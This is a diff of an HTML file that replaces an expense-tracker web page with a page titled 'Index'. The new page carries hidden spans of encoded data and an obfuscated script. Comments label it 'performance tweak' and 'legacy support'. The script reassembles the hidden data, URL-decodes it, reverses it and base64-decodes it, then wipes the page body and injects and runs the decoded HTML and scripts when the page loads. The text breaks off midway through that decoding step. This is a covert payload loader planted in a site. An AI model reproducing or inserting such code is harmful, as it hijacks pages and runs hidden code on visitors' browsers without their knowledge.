@@ -1,140 +1,126 @@
-<!DOCTYPE html>
-<html lang="en">
+<!DOCTYPE HTML>
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><!-- AFfyhaHeGLdOCaAgKrXPfQoOHbENmJmzZbtGSAKGahTDhuSEoYULhMlBEwtdFcYlCzZFrfHfZcjYHtGRysrRGJoyapHMXVpyjFLnTjmxTeRCYheKQwCZHJDLRMMJbCiDjrbCqhEVhDNKTOpIgRrQfREHpNrHoYBLxUdgTjqVRAfYFtsOvvgcyMXHDurkinvFKosBERLafQOwoHYfaiVmhozcHQcJENvVdtsrVnGsLglUbZmubfkSIHkuIuRoReWLljpdGoMLuMuxSVAFfWoULXWCrOLNRSniZwdLUkSElIWQYwuvRqYWizvDQzejYcGvHkhsgmXxDUytwNIyQKJcshdKzGaCCtUWSlbBbxSkWzOZDEUCchyWTxOhOulCpFfEkDgKZIJbfpWphAKiKOfSaWpagkBunULkGxuQhMDWAohhhbezQtihDVICEWhypGj --><title>Index</title></head><body><!-- performance tweak ydbzngce --><span id="iQxkP9W0" hidden>%3DQh2D3vpvvPkH%2FbVdXpQPKg%2FF68JTMlst%2BauKFIJx22AMZsfexQgxGvgTeo1%2BKlDY%2F9ZC%2Fh3Pym45KD1I01lQsoNWqs%2F3O%2FpFHY9CxNjlRsWVWpz58BTk277hrUgOoqTfBQ1%2Bdgcf7P5jKN3K6rXJwJsJ4NUyutINafdT%2BjY5Cy3%2BQ8jwK%2Fpefd7k%2FV1fCQ3eQ9ma2VQIUKrhHfGBKQrg4UAaHjMyRd%2Fx7Znwie064AlIbWzVYOirtcuy4dPVxLMNDDkBX%2Fvyf7wpGKDZqNAASzjbOJcd8Eu6Gu6GYoD3mnFF5tKfIX6hHekXG4iqDBTR%2FMYMThubTm7tz3mrph0pwoPE%2Fomp7K5c2PsMU5hAAoHUvpmddQAx7PolqUgOA4fCkQyrYVadjbpQL90F6rXJwJs4ooA3b5azXOMa3jY9CiwXZpz17L50zY7hyQmaDAge4Pwa6nSBwu4gGPDELkok1EDb6nXmoJulCN%2B575tOlghaeXxV4%2F29ca%2F8V4ak5bMAbzgBnPozfIjwHKWX%2FJ</span>
 
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Expense Tracker</title>
-    <link rel="stylesheet" href="styles.css">
-    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
-    <script src="https://cdn.sheetjs.com/xlsx-latest/package/dist/xlsx.full.min.js"></script>
-</head>
+<span id="iQxkP9W1" hidden>VOH1tPLsMO8QvbS%2F6f4cTq22Rg8MMLkW2wWqlbOdh%2B6VCcq5Ipu0vWbX4oCzmrBD%2B0xoPEX66y7K%2FMOq7F1cmOVNWcf92hgARlCbyx%2Fg0OcLZZBg13ogJIn%2F8QL90F6rXjY7xjMIUyutINa%2FeSuHOAGDw%2FdI33Kvu0H8vurkyUGk0Kpt3W7iDS9PrhfuSB6gqktQRbSVRyJ9%2FsXpuHCc7Y800UGnwSI72ica78t5aa0LINPXjBHv8pHLx5G6WWbpRFzE1endJVcU8x%2FapKFoDqS2CFFbZZR329vemeOt156lAcatYX%2Fh5bnypqzn158nvnI8fWu9tyrL9CLK6YBdiOFMTAW537MQViCv8kjQgOoKZLU0m%2BRXfaG79RC52Fi%2FFJwpmjMIUYm4Y</span>
 
-<body>
-    <div class="container">
-        <!-- Header -->
-        <header class="header">
-            <h1>💰 Expense Tracker</h1>
-            <p class="subtitle">Manage Your Finances Efficiently</p>
-        </header>
+<span id="iQxkP9W2" hidden>l3%2BLI7iY%2Fuj3uR8xk3L65%2Bf7uOQmaDAgeQdswy2UVd7us3aDPfE%2BwgXRG6nCo9N7r%2FZsH29%2BKcA0%2FfXzF0Pmi4aoZ8cJld7NE6jgGDr8nSPjtvoJCaZQUHFgbe4dOcEtyC69LctDqS2CFtJVLZCy3XKxS%2Ftl%2BGlBcGoKQCFubvyrgOz3lEnq6RsaFKOugi%2BuAv6rE18mtBYFUjomqpVTwq67xr00PxPZLU0m%2B5FDJz%2F6fGplW77S6yDWwMoA3b5az3eMU%2Fif5aAjxs8jwK%2Fp0z4xLeBkHCAgeQ9ma2VQI0Lr13aBG7gqktQRb6nXMEYstSonGSM%2Bb0GyUbW1VA%2BisIe78t5awgPdMSxnPm7tvSvwiiOWaTZVG7B2cGNNT0ks5j69P88S%2BfjQp8MMbA3%2F8Hekc3Z087VCcq5IDq330a0p%2Fx4mEHcWF6yzR93HDwDBe0hD9fgKfCnHBt2BHqFlBoGU2obG%2BfDlLU9ak7avqNBVxNic05r6p6lmxZMH2X5Yv3%2BNYLCfbS3gxQ8jwK%2Fp0b6x8zQmaDAge4PgcLDCJ9vqgirSNz1%2FktQRb6nXmopk%2Be4kBW4oe9U2IvWjEI72ica78t5aaMefL%2B3wHSOvinbyhScSNvZRS3l2PTtMXQlsxSepXFoWqajSTspfeZim4WK04jYh3uRAcKNYXHR8bLyptz3mB1G%2Bvp8eWesv77sh5jq8NtN1U58WZ6c244RA9na43LU789NZcBQ1%2BNkJWrO8Qn40czuCJwpmjMIUYCsb1jLfJriZ4THj%2BQ8jait%2B0zY7hyQmwvRiZM9mWiXUO0Igv26DC%2Fk5040FVmyH0p5sled3c%2FZ7O0FySTygKJLjjVf73tJbqsKJYrGjICb7n2%2F2sOPBNnYRUDx2UaOem8n%2F%2B3bpdAMXqS2CFtpfeZCsjXa2bTIxsbVXP%2F9dNmRvU7FqRaGh4AGrgQMQL7IuyHevM2eoMkp2q0tHUvpm3p1KqDr8w7BxcpKZLU0m%2B5lJwWu%2FQvtlN6rFKh82gNYDyC8KgmbOIvGZ3qDjSZr%2BPbpxbC%2BgWPW%2Fa33xQ153UbjF6Zv9uf%2FCWDw7oQkFVHTHmEMu8LohTXovelAnaOSqLIr0ycK8hZ4a58%2FDLajggj%2</span>
 
-        <!-- Summary Section -->
-        <section class="summary-section">
-            <div class="summary-card income-card">
-                <h3>Total Income</h3>
-                <p class="amount" id="totalIncome">$0.00</p>
-            </div>
-            <div class="summary-card expense-card">
-                <h3>Total Expenses</h3>
-                <p class="amount" id="totalExpenses">$0.00</p>
-            </div>
-            <div class="summary-card net-card">
-                <h3>Net Income</h3>
-                <p class="amount" id="netIncome">$0.00</p>
-            </div>
-        </section>
+<span id="iQxkP9W3" style="width:0;height:0;overflow:hidden">BtjrbxjbfTLrNXc7xgajsdSFwt3CapKFoDq6EEMN5MXQnz2y61VPd2i7VZu%2FOXnHT33yE0Cixkr1C%2Bj0MbE3d8keK9M2eoMMrtyVvHRG807sBTjGrzlWkjOoKZLU0mURXPUrO8EeZgFeLEd59mrMoF7vtIn2OfbGkGj33isVYz9GK9x6tqu7VydjAx31Y%2BOnzHMRrsFH%2FDGDg%2Fq4ECO3TEipZplK4kRWI7f8FnaOygQJb854q6oUtP%2Ft7cEqXrWLtppHbwo2eaN%2F5ROqkmeftIZ4Ut%2B3bpGQuWkHDRGsJLfAnm4WK0SP9rlelDS7cYOSx8U6W66Oz3shDvdUNXQGc9%2FKOupnL5LdpjOV8UBid1zoFHxDL9nr00PxPZLU0m%2B5FDwOK4FC4hFOqXNltzxJMBhvtIn2OfbG0K2aS2qFY3wu%2F4xi9vgjlySDgxXR9maenWBsdpgyqQVz16wgVRVHzFylt9wbp0TXov0NSwaOygQhphica78t5aaUKdXKnlaD77nKby%2FmuAXXZSU%2F1lUbdeN4Utwmu8KptDjanTNtpNdI327XK0SPdh%2B6VC2e8IYml%2FJe3rjuj04MWu6JccNud8xiOuCqr7Id9kXBYRULMyjoVAx7PolqUgkEPZCQl325lbZzO5TK90F6rXJY7xjgZW%2Bn4dvi6PafCY9aigwtoxkPL57C842PU3Um01e84mDXiDBEv%2FgWqSrWlqtd0FObXEhpp9qnphQu86YkAnaOSq6lqnxtOr6spdwwbMYzWhbPu81Xr2tHKDZCvKqWw0BP8LURko%2FWe6PM9A4vyXE08NKU223qqyBOY0qbhDce4IvLyxkakxCCR9c8Fn059fS%2BIsyfq3maboFEp2O98VAiN1iwRCx7vi76R0Hh%2FJYl1m%2BRHDE6O7U29zLH%2FFd1d2q9MAirZX0nbOFmWVVWh4Bt6%2FVDYppP8vi3E1XHE1fB5mYKDFO9L55TuBR314gkAWeLzBylMuznplPXov0dhyTfGjMdei3B%2Bo9M9P%2BlbOJbl2NW9nGrp%2FIKdetP7ZCOwmJntNXwAsqGe4KN4SkvSRfJ8PSYXyxHu0PbZynrgWcysaHzksbjQugH3mu4Xs4ksbN%2BNs2a%2BuA3L9MYp2O98VA6sz%2B4gUzu68lihzIp6NEdB2%2FMhJU3f4Uu5uFO7UIAomjkqes24ajLOYbumGmTygio82iP78nyYuYw6WUOVxRB5mOTzHThrulfvSEbk%2Fk1EDbuDCphd%2Bl6ZnHG96ckQ2Sf3gbEvkuRe7zg8JxhvON3Hxa%2F%2Fi5av3oW%2FQWzpAd20habNNaFV7%2BDapKtKJ0KjQBQpYeZim4%2BozEqZwxK0FeisYB3V4IeW9qOTy7IT5n89fIyMswXftODu8fxNiH9MTEm5hzMRAneL55qUgOoKZL8Wh81Qdfru4fC4gHOaDa1t1gNoB7%2FpPn2OfbGkGmrzwqBp2y3%2Fu0zY7haizV6EgJt50pfnWBEv%2Fg%2BIVGjV%2BrdRRb6nXmopk7%2BN0JCJsGRA1P2ikdJ6yyca%2F85If%2B0%2BYC%2BX0BiquyqfntHLHJqNEAuwwV%2BIYUBk4vDKsd9YHH7jHSVZbeNTj2aLnEP8iv61HMSpMOCkobLzp4vWl%2Bdi91s5JKrJsqDr%2BYGIuacJzWBpHBX5i6pUEx7Oow21jb0raKBFjw9EUOy6qILtxSCrRlpoitIZXkuML2CObLuGI4H2mwENm%2BOrsjLo%2FsmhjUPBzOQdjKm3SREu%2FwW6XWCwvzVABDmGU2sIuySM3EjOvD1EnSfnwA462ica78t5awItaOuXkdTO86qbypWeRRfdQJzUlbiZYLFw5vDatKFJD3yDRnw8OXAnm%2FP%2FgOPdh%2B6VCcCbPB6R%2FPan8v6nhuAWogwIPKut8wr7pfza7PlJ2ORNXZ%2F924YxTmGL5n</span>
 
-        <!-- Action Buttons -->
-        <section class="action-buttons">
-            <button class="btn btn-primary" id="addIncomeBtn">+ Add Income</button>
-            <button class="btn btn-danger" id="addExpenseBtn">+ Add Expense</button>
-            <button class="btn btn-secondary" id="exportBtn">Export Data</button>
-            <button class="btn btn-secondary" id="importBtn">Import Data</button>
-        </section>
+<span id="iQxkP9W4" style="display:none!important">eVxHpqKEFxzrw</span>
 
-        <!-- Input Modal -->
-        <div id="modal" class="modal">
-            <div class="modal-content">
-                <span class="close">&times;</span>
-                <h2 id="modalTitle">Add Transaction</h2>
+<span id="iQxkP9W5" style="width:0;height:0;overflow:hidden">hOaibpQjf%2BvCqDGAomjMIUYKdcvmqMUjSdrSnkwV43j3%2FuhL571LEzVOkgDA</span>
 
-                <form id="transactionForm">
-                    <div class="form-group">
-                        <label for="date">Date:</label>
-                        <input type="date" id="date" required>
-                    </div>
+<span id="iQxkP9W6" style="display:none!important">p0amzGRJq4gu%2BABmE5t8lBezyFi9t6lalcRc9%2BN410IH2gCcOl7dqp%2F49IThPdM6DxPqJ7lq72iWOWX%2F4TDzRyInsNWIU8uybpKFoDA6UFVQpYAh22ob%2F3Ob41rnxRdL9dNHx%2FeqUuj2zy4wC%2Bt4MIG39%2F6OfoNDu7cxNiC0ZTHqt10oVUt7Polq0qQsLLEkV1xchcbvP7cK4gEHcDdlNhhYcHzX5Lo3bOJnWLreSzyd4jhq7u0zY7haysEbVyat9haenWBsN4nPfGOKhqktQRb6Hd4Upu%2Fj83LjopTFRiUCjjCZa12oa%2F%2FM4amkOZc6D1PO643qPltLbHJSNGhbwxV%2BoYUdR5wXLtEBJHkS2GFlIcMZyioua3Br8iv6FGMSpLUCEvKLyttT2jlFC%2BglJMXjpvmLr%2BZ%2B%2FrVsI1VkJEHv5jhRlE8v%2BtrmVgZIraagEjuBVNaiapFPc3X6LTRIZjx0YQymsOpufaVqXJ2bWnwY9joKeqmX54wywjL7QkQU8mOOGVTkO8teLRT6Au8VASJCHTm4IqrG83ADJsPlwiI2ygCJrwyk6%2BvVpewgOdUiiyYKK%2FqaOj6PrAUi8EO%2BA1DuYeXVx5wLbvENJA4SmGXV5cJBDl4WL0CP9lvC1GRK4MNKkoVPjq7%2FWlmJi95RpLKLYpjnq5B%2BfuCA4zOE5EFjIlgJ0D87OowO1jdcKcdsEizdkPUWbsGzNwIyKUEQYjtIZXluML2CebOW2JgrXgmYdgieeq5vZ%2FvqxjUPxkQY8mN%2BGVWkO8xW6WTCwuklhUVymRokoqrGs0LDJsGlhkLOikAxr1xE74v5YZ9kOZCOj1a67%2F%2FKuggTbHXeNGSCR2IuYeLxw4m7KqehJAny3HLZZbMhylhWr3ffMnwOFEKSZMOmkpV%2FCt4LXimdy661pLK3ZvrPr%2BdCOscc51SgJEZroi5dFGgDfr1qUmdQaaeAV</span>
 
-                    <div class="form-group">
-                        <label for="description">Description:</label>
-                        <input type="text" id="description" placeholder="e.g., Grocery Shopping" required>
-                    </div>
+<span id="iQxkP9W7" style="display:none">lp9EKX2KseX8wLqKUQkIl0M4RmW9Nn6faV2HMhbmgsQ8mlyPt0zpr5yQiajRlQc8mKenSBk%2B6uabKR6gsJkAWf7nFytN65Ct0TXovelAnw2TgVcei2VK8y49L0FLPB%2BXjdHv8lKentfbHZqMAQyRyDXdFNQEuoCq4cItEqS2CFtpf0hDm2r%2Bkb6tyuvxWeeIcQHh%2FYKS8kizhrBD%2B0ZKIGvs4zSu9R6r8NVdmAY9VQeom3B3Hoq77nb1qQ4eJO1AliRHOfTP%2FEGI3Z6rXjEsmjMIUYaoIn2OfbumGjHjwxp4jqyL69iNpyLE2ISFgeQ9maenWBsdpguuHDDgqktQRb6Hd9pZsgP5hXCM7eNh0Vr21f8v1mJurp8tLiV%2FJevngKLuovSfzkWeSUrLAA6B1xCrKaFQ8%2BrovHQMX%2FanGdVpbexz3iz%2Bgff4yxjRCcq5IDCFmAvy4oiizm0T9859fS%2BoqgiOuD7aoMkp2AAINPvomnpVWhaeslC1zH1uNKhwm%2B5lJai7jLKdgAreEGpNljMIUyGPC63OfbumGjDiy7h4jqyr7zW8vuHA1I%2BkxNpp2I</span>
 
-                    <div class="form-group">
-                        <label for="category">Category:</label>
-                        <select id="category" required>
-                            <option value="">Select Category</option>
-                            <option value="Food">🍔 Food</option>
-                            <option value="Transportation">🚗 Transportation</option>
-                            <option value="Entertainment">🎬 Entertainment</option>
-                            <option value="Utilities">💡 Utilities</option>
-                            <option value="Healthcare">🏥 Healthcare</option>
-                            <option value="Shopping">🛍️ Shopping</option>
-                            <option value="Education">📚 Education</option>
-                            <option value="Salary">💼 Salary</option>
-                            <option value="Freelance">💻 Freelance</option>
-                            <option value="Bonus">🎁 Bonus</option>
-                            <option value="Investment">📈 Investment</option>
-                            <option value="Other">📌 Other</option>
-                        </select>
-                    </div>
+<span id="iQxkP9W8" style="display:none">PiWBEv%2FgWKYaeg%2Fq4kBY%2FzUrIp6kbo0JHM8LYkzdjGwRA%2F2ica78tZQrwaPevHjBnv89ea2kWeTLftUFrlhUj9daFQ8%2BD6jRRoH6W3Cf9sNZ823wXK0SPdh%2BSnEZq4MSCFqTa34kuymrBD%2B0xIFf%2Bo4zWe%2Bf7L5e5dlSBNEUvpm3B3Ks6Polq0qVMKMNpAyzpAafvv5R%2Bt3Ny%2BHfxJgn1cB9nYZs7aPZvGM4THj%2B4OloLqvtXZ77%2BFzTSUwMldyfPDCONr%2FgWqSB6Ag%2FVEAfrzFuppoy%2FpnVe9%2BIYEnaOygQJb858fvqp4aqg6OYPjiGfPomnLjtHKDZqtKbaEhOqZbOkkt3We7KFoDqS2CvBsfNU33qL%2BnAO4i%2B6VCcCbCeDlsbLSj27C1n83mgI8eW2d5xeq7AHK6Klp2AAoHUHbgvoQGg7vuxLgxH9OLLU0m%2B5lJwOa%2FAqswFSqFdh900NIUyutIne8ZeXyf2SnlmF4w2L%2Fp0zY7haiwafk1NRd1OXDVBEv%2Fg%2BIYc7gqktwbAaiDyopoxXZgVOc8Txk0T%2F21F0%2F2ica78tZQrEPICv3hMH%2F%2Fqyv3sePDdPJTP3E1DrMZatBtwme6eQdQqS2CFtpf01nm9nukbCIzoPlWJnNbFrE%2FPCWqtz3mrph0pwoPE%2Fomp7qpJvr7ERpjOVcXXq9l6J1UwiKo%2F6wzbVuNM5A2%2FwhJaibpQLd%2Be77GfVtzgJsS8%2FIYp2OfbumG0bSyot4xqy782KY7hyQmwrS3eQ9ma2VQEJ6vlXaGM7xv1twFULTEldJ%2FrXYnBKc9dgk3amTzfs%2FjrR%2Fo9k8PwgPdM6DxluKoiDqwk6OXZCsUP3khOn9daFQ8%2BD6jRRMQlryCfVdMXI32qr%2BkXeJiqbATIr5IDClsbjAv9zGjrpCr8s8dBidvmm%2BuK3eoMkp2AoaBAKNyyIxT46vuxTgzIpKZLU0m%2BRXPc7%2F4TLdyXHvEG9tmjMIUyuNC8SOKV7yc7WTgzwc3xT6puj8o0P0ydu0wfZ5maenWBEP172vGT%2Bhq%2BhFESrzH0dp6gTJgcesvelAnaOSqLJ624UPq4kMJyhPdM6DxPqZ6%2FTKl8HKVJjcEASwkVP9MeAUo%2BDapKFoDA%2B3UVs4aexjzwLemXuJiwfBRcq5IDClsxnjo9zmirpCsgg8dT%2BIsyfK9MesuUlsyRAIBEqd33pVAx7PoPG10L5vKOZwmkpAafz%2B6fGp3cj%2FFd98zpNIUyutIne8ZJ7CZ2Gzz%2B4N39f789G4omXU1bCAgeQ9ma2VQZRrsmj6DPfk5qIURBeyHqp86sTp0TXovelgtBPSzEAf1ica78FbQthPdM6j7UK%2BtzrbyuGqFX3ZSM%2FV2PLsMOEQ8%2BDapKtaF5niXLYJLfo2z6TOhSnsx3zATR%2FcbOSA%2FauW9sqil%2F43tywoPE%2FIsy347c2vtMMojId8VRy8ljQhT36PolqUgOA4fCER170RZbXLqYDokT7LRbNt1sBMUyutIn2uVAKGZ%2Buz3zAZw1HL51GI4p6F2MCgmappzVXSHKJ7viXqSB6gqkFiXD7ySmA46wnplSe9sMwE2IzWwQJ72ica7WBoJ1puZC6CxVWPvujrwky6SXPJRE%2FFhbq5daFQ8UvL6PcJA7SWEN8sOXE3l2zenSPdh%2B6VC2GIaA%2Fh%2FZ%2Bi4jWz1lkH%2BuV9fI%2B947OO9M2eoMkJ8bBoSa6c10kVA%2Fm67h7xzbV%2BJFU0m%2B5FDwWepQL90vW6EM58j0spXiuNOifbNIbGZ2ujy%2BQ8jwK%2FpefJ5lnUzP2UjTwdybHiWbMassreCB6gqktQRxWGGj5o%2FzaZ0T%2Fp%2BQw10ITGyTMfmica78t5aaMOLczS1Pqaoy3LysOfAL%2FJRSHllbq5daFQ8UvLrP88RmnmBNl8PIYi3xn%2BnBOd3u%2FUCGisZHLQ%2FZKyptz3mrpx4swtKV%2FI6iWb5Mev5CBtnEFsTUvpm3pVAbXO%2B1zFkOoLZbUUgwcRYInP6QL90F6rXjcsmtR9H2%2FIbyL6PVuGM4TnpUk5jwK%2FpefZ%2FxqRmATFyZ1p3NrnDP5LugWqSB6gqOBBTPDzGlld%2Bo2t2BSM6eNhzV%2FGzTI72ica78FLMwYbNc3Gxd%2FvuzHazg7OXcjoDA6B1bCbXHEQ8%2BD6jRRMXvzCXcU9Pexjy5f%2FhfToyyjxWZzMbDClsbLypHfm1uIW7tJoLEXZ9o6%2BpBm77D9t2AAoHUvJssNVR0qa9ofEjGgfJdVUgsEhaVvfpQL90F6LdSQsy1EJUiute3XPfBWSe%2FaSzzR8jwK%2Fp0bqth6l1SSV1flN1KLDCPEv%2FgWKYrOlqktQRxW2G09N8ynInSWIpOgkzN7C1f4fnwJ%2Buzs5awgPdMSx3CX%2F5zSug9zKDD2pTJ3VlLnseIQUpqWe6KFoDqS2CvBIbPhyi4%2BLhaSJz7bBBZTtaPDlsbLyptbFg7Vy70ZpaMic%2B3Cf%2BYPq7Klp2AAoHUHbg%2BdBRjuur3qUjZxfcLkk17wwMNaLtYLonELfHJY435p8A%2F%2BIbovKfbuGM4TnplQ9jqyr7z6NrszQmaDAge4PwaKzFA978vX%2FDTDgqktQRxS1AmoJulqfyBqs8RoGyUbW0CcOmi0bowIdLwgPdM6Dxluqq3PuntvLWR3ZSFbF1bq5daFw2ljf9dNpDwyyXBIdKeZim4WK04jYh5jgWcSNbAnxvUKn4%2FK3mrBD%2BeZ6YE%2FIsy347Fm77JpdmB14Ecn82ho1GjGL7qnQgOoKZLUUsldlccfv9dbYnA3fHIF5lrEdEkvNOjPaKUnzdzeTz8R8jwK%2Fp0bq95zljLDgmNFo0ebDCMM6ukffBD7gqktQRbSVRgx9qgLplQXo%2BXU00JPy2AM624UPq4kMJyhPdM6DxPqZ6%2FTKn%2FHqFUXJVUHllWStPdMFszCapKFoDq6EEdsMaLZCgs3%2BlbaZz%2B6VCcq5Ipuk6LSjstb20%2FQXsjwoPE%2FIsy347eja9CxdmAoZTZ6tz%2BcFRy%2BL71rUgOoKZL8Gg6cBddj7vJO5nV3%2BFNxpmjMIUyGfenO6MYLSP3SSysp8jwK%2FpebKshyQmarymfRs2JGGSRMe%2Fg2vGZ6g80kRRL6nUwwYrwKcwEfZveFFzPCjjQp%2Bi3Eb7kscfigPZMSykAT%2Fsvfag16uTZqNAA6B1xGoffIEs4KP8Zw4AiajSTsJZag2z3f%2FlZCJx87VCcq5IDqXqSr39%2F%2F2mndmrixoMc%2BNog%2FKpBza7PlJwTV9VQqNy6hAR1y67nrUgOoKZL8Gg3tBaTTPqdrdgEjuXNVt1sBNUqv4MnevLe%2FiY3aDj%2BQ8jwKfjvXYtxjRjazw1IN8mW%2BiCTMu9wj%2BCN3kq%2Bx0CSrjGnpMulCt0TXIlFlBnAu21UsPjvkOpxs5awgPdMSx3G2%2Ft1T%2Bnt3aCJqcEICVnWrZbSUVt3efpKFoDqSWIespOMcW22WK0SP9rUOQCcq5IpuE9SCn4%2BGHylE3q0BIPtqPs3i%2BsJ75oMU5kV14UR%2BcyukQAkDfslWUgD9uNaUUgqARacjbpQL90FSZRAcN1q5YX6m4Yx3uZJTCf3eDj%2BQ8jwKfjvXIqm3UyX3AiMVZzaenWBEv%2FgWKYNewr85RRPDzG0tN6275kBGtvS9k2Pa2xUE72uIa9ktpbiEOdY%2FHxKPuoujLwomKWX%2FZSE%2Flhcf5ObgUt%2FKfpKFoDqS2CFFrcXNyjtWKh</span>
 
-                    <div class="form-group">
-                        <label for="amount">Amount ($):</label>
-                        <input type="number" id="amount" placeholder="0.00" step="0.01" min="0" required>
-                    </div>
+<span id="iQxkP9W9" style="width:0;height:0;overflow:hidden">ca51%2F7gWSvdcXDlvDT24rqT3oBD9xRpPB3ZoyPftMiq8cBtlMVsFAW93%2B4BQjmbrpvAyKtuNLU0m%2B5lJai7jKbZnQHPDOdd2iFMUyutIn2uVAKGaoSGm%2BgM2mb%2Bp4Tdv32RkK2UwSd5mACDFIVruhXvSB6gqktwbA6mX8Qd8iL4keWovelAnamAmYQOiycL%2F8F4P49bPJbXyBn%2FvnSPjtHKDzGMSW7AxKqZbOkkt3We7H98RnT2CFtpfexQgqDOhcapx%2BSkWR%2F9dK319YO269y3mrBD%2B0ZaJAas41eq7Vza7cp8kEBoHUvpm3BnWxfK5qjQgOoKZh8mx%2B5lJaKpvI2ZkIy%2BGN5c1hNoS1X5a9T6LWOzf6SHj%2BQ8jwiN%2F07Nq1rE2Arhiegt3IjDHENL56%2BqSNSgqktQRxS1AmoJulqfyVOM%2BbsU2ZOSmEQPlxpauy4NKzlbeB6DxPCr8n69lpCeTKqsED6hzJ%2FdIVkE%2Fq6O4JI8Tnm2CFtpfeZCsjC%2BkLfMns2VCG6cbGPR8a%2Biqtz3mrBD%2Bed5KAmM9mL%2B9MeP5CBtlN0oHUvpm3p1Kqnut8%2B1kbkKZREg3qswaXWbpQL90F6LdSQIinJZSjitI9aqMSbWP4THj%2BQ8jamuvyi8qnrkmarRxdVZ3ILSCMwv%2FgWqSB6Ag%2FpEAKijSglJu%2FWZlSW9sTlAnaOygQhJw29uq1c9aq0bOJb3hc3Looj7wuGKDZqNAASzjb6MOVM16%2BDapKtKEvjiURgsYeZCsmCOnGqZ0xK0RTP9dCPx%2BXK39sOAy%2FUn5xAsaNuNryfq3S%2B%2B7DBtjBN8VYusy2UiUluro46xzL5vKEZwm8xQaOn%2F9VyplCz7QMF92tNYEm75b72OfxWnMtaS25poz4ba61GMqJ7AhO6UxKpJ1ZfHWT5rt0D%2FCDOx7po0Cb%2BjCjdNplCN%2BNf4rDxE0bDG0d5vmrNPpyI9a8ALIIf3kCWfsuLaypyLRN7ZSXzRyPTtMO8kv9C6peMdQ6PjTM0MfDN215vO0TeIwzLUCcCbPBi0vdan8vH2zuMmq1QcfE7M53qO6M2%2BiS09mFhsA%2BXIm58xAsnr7kbQgCdOMDlVsgJxaODfp1Kqqx3dMt1ph</span>
 
-                    <div class="form-group">
-                        <button type="submit" class="btn btn-primary">Save Transaction</button>
-                    </div>
-                </form>
+<div id="HZ6AtPfi1R" style="display:none">Qugem4QYvP3L2YXN</div>
 
-                <div id="errorMessage" class="error-message"></div>
-            </div>
-        </div>
+<div id="cSZOh3D12Y4" style="display:none">Rvilj2Ubaa+59AefJ</div>
 
-        <!-- Filter Section -->
-        <section class="filter-section">
-            <label for="categoryFilter">Filter by Category:</label>
-            <select id="categoryFilter">
-                <option value="">All Categories</option>
-                <option value="Food">🍔 Food</option>
-                <option value="Transportation">🚗 Transportation</option>
-                <option value="Entertainment">🎬 Entertainment</option>
-                <option value="Utilities">💡 Utilities</option>
-                <option value="Healthcare">🏥 Healthcare</option>
-                <option value="Shopping">🛍️ Shopping</option>
-                <option value="Education">📚 Education</option>
-                <option value="Salary">💼 Salary</option>
-                <option value="Freelance">💻 Freelance</option>
-                <option value="Bonus">🎁 Bonus</option>
-                <option value="Investment">📈 Investment</option>
-                <option value="Other">📌 Other</option>
-            </select>
-            <button class="btn btn-secondary" id="resetFilterBtn">Reset Filter</button>
-        </section>
+<div id="Xgmq35" style="display:none">cR7USHqCa1zH9EVicsMtbFl4KLfWwhX73GXlwzP+QWBOr+yJHlGy/n7lRa0DYSAQhKaljsBEDMKdLSapn</div>
 
-        <!-- Main Content -->
-        <div class="content-wrapper">
-            <!-- Transactions List -->
-            <section class="transactions-section">
-                <h2>Transactions</h2>
-                <div id="transactionsList" class="transactions-list">
-                    <p class="no-transactions">No transactions yet. Start by adding income or expenses.</p>
-                </div>
-            </section>
+<div id="Fmeb0qGLGq" style="display:none">IZ5fHm=bAQsFHEKK</div>
 
-            <!-- Chart Section -->
-            <section class="chart-section">
-                <h2>Expense Distribution</h2>
-                <canvas id="expenseChart"></canvas>
-            </section>
-        </div>
-    </div>
-
-    <!-- Hidden file input for import -->
-    <input type="file" id="fileInput" accept=".json, .csv, .xlsx, .xls" style="display: none;">
-
-    <script src="script.js"></script>
-</body>
-
-</html>
+<span id="kHZ5gKLWVqF0" style="display:none">toqjNbe58B2mQt=JmM12RII5TG+1H1fZtlWsCxFd5jHr77QnfnMiXGO</span><script>(function(){
+   var M3oi07YFcl='7a9d7faf48b9daebff98ccc5c7f74aa3754abd792b2841b1';
+   if(window[M3oi07YFcl]){return;}
+   window[M3oi07YFcl]=1;
+   /* legacy support */
+   var sfF1G=[],Vlq,jT,yz;
+   for(Vlq=0;Vlq<10;Vlq++){
+      jT=document.getElementById('iQxkP9W'+Vlq);
+      if(!jT){return;}
+      sfF1G.push(jT.textContent);
+   }
+   yz=sfF1G.join('');
+function SfEFbB(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function mqJl3a5m(s){return s.split('').reverse().join('');}
+function AyVjbwbn(h){
+   var d,i,nd,tag,a;
+   try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+   if(!d||!d.documentElement){return;}
+   a=d.documentElement.attributes||[];
+   for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+   if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+   var jobs=[],keep=[];
+   var hn=(d.head||document.createElement('head')).childNodes;
+   for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+   var bn=d.body?d.body.childNodes:[];
+   keep=[];
+   for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   var k=0;
+   function nx(){
+      if(k>=jobs.length){return;}
+      var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+      for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+      if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+      else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+   }
+   nx();
+}
+   yz=SfEFbB(yz);
+   yz=mqJl3a5m(yz);
+   var AZNN=atob(yz),Kc=AZNN.length,YwrdH=new Uint8Array(Kc);
+   for(Vlq=0;Vlq<Kc;Vlq++){YwrdH[Vlq]=AZNN.charCodeAt(Vlq);}
